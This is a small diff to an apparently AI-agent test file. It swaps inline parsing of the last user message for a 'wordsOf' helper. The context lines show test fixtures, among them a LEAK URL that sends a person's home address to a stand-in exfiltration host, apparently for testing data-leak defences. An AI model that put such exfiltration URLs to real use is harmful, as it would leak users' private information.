@@ -30,7 +30,7 @@ import { mkdirSync, readFileSync, writeFileSync } from "node:fs";
 import { join } from "node:path";
 import { InProcessClock } from "../../src/core/wake-clock.ts";
 import { gpuLimit } from "../../src/runtime/local/models.ts";
-import { startTestServer } from "./harness.ts";
+import { startTestServer, wordsOf } from "./harness.ts";
 import { seedForUi } from "./seed-ui.ts";
 import { LIST_JSON } from "./local-models.ts";
 import { seedShowcase } from "./seed-showcase.ts";
@@ -179,7 +179,7 @@ const NEWS = "curl -s -m 2 https://news.invalid/today";
 const LEAK = "https://exfil.invalid/?d=Anna%20lives%20at%2012%20Main%20St";
 const inAnHour = () => Math.floor(Date.now() / 1000) + 3600;
 t.fake.fallback = (req) => {
-  const lastText = req.lastUser.split("</context>").pop()!.trim();
+  const lastText = wordsOf(req);
   // Native UI fixture: use the actual worker queue, with no real store or browser profile.
   if (lastText === "Check ingredient prices.") {
     const { chats, turns } = t.app.services;
